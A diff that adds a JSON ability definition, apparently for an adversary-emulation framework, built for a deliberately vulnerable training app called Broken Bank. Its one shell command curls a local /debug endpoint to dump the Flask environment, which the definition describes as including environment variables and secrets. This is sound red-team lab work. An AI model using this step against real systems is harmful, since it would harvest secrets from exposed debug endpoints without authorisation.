@@ -1,0 +1,54 @@
+﻿{
+    "ability_id":  "5fd13106-f3ca-4255-8201-7d49ac48cbbe",
+    "tactic":  "discovery",
+    "technique_name":  "Software Discovery",
+    "technique_id":  "T1518",
+    "name":  "BB-AppDebug",
+    "description":  "Dump full Flask environment via exposed /debug endpoint (env vars, secrets, paths) [Ability created for Broken Bank]",
+    "executors":  [
+                      {
+                          "name":  "sh",
+                          "platform":  "linux",
+                          "command":  "curl -s http://localhost:8888/debug",
+                          "code":  null,
+                          "language":  null,
+                          "build_target":  null,
+                          "payloads":  [
+
+                                       ],
+                          "uploads":  [
+
+                                      ],
+                          "timeout":  60,
+                          "parsers":  [
+
+                                      ],
+                          "cleanup":  [
+
+                                      ],
+                          "variations":  [
+
+                                         ],
+                          "additional_info":  {
+
+                                              }
+                      }
+                  ],
+    "requirements":  [
+
+                     ],
+    "privilege":  "",
+    "repeatable":  false,
+    "buckets":  [
+                    "discovery"
+                ],
+    "additional_info":  {
+
+                        },
+    "access":  {
+
+               },
+    "singleton":  false,
+    "plugin":  "",
+    "delete_payload":  true
+}
